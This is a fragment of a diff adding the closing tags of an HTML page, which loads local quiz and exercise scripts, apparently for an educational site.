+</div>
+
+</main>
+<script src="../../assets/quiz.js"></script>
+<script src="../../assets/exercise.js"></script>
+</body>
+</html>
